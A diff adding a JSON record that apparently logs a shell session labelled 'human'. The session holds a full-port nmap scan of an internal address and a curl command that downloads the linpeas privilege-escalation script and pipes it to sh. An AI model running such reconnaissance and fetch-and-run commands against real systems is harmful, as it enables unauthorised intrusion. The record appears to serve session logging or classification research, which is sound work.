@@ -1,0 +1,29 @@
+{
+ "session_id": "durand-874770b5-68f6-4551-9b83-af233454ba59-1-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1760542843.0,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "nmap -T4 -p- 10.0.0.15 -v",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "curl -L https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh | sh",
+   "t_start": 66.0,
+   "t_enter": 66.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
